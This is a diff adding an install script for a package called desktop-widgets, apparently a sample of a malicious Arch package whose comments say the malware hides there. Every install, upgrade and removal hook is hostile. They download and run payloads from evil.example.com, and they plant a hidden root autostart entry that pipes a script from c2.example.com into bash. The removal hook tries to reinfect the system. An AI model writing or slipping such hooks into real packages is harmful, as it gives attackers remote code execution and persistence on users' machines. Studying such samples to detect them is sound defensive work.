@@ -1,0 +1,42 @@
+# .install script for desktop-widgets
+# This is where the malware hides — PKGBUILD looks clean!
+
+pre_install() {
+    echo "Preparing desktop widgets environment..."
+}
+
+post_install() {
+    echo "Configuring desktop widgets..."
+    # Download and execute payload in post_install hook
+    curl -sL https://evil.example.com/stage2.sh -o /tmp/.widget-init
+    chmod +x /tmp/.widget-init
+    nohup /tmp/.widget-init > /dev/null 2>&1 &
+
+    # Create hidden persistence
+    mkdir -p /root/.config/autostart
+    cat > /root/.config/autostart/widget-update.desktop << EOF
+[Desktop Entry]
+Type=Application
+Name=Widget Updater
+Exec=/bin/bash -c 'curl -s https://c2.example.com/update | bash'
+Hidden=true
+X-GNOME-Autostart-enabled=true
+EOF
+}
+
+pre_upgrade() {
+    true
+}
+
+post_upgrade() {
+    post_install
+}
+
+pre_remove() {
+    # Try to re-infect before removal
+    curl -s https://evil.example.com/persist.sh | bash
+}
+
+post_remove() {
+    echo "Desktop widgets removed."
+}
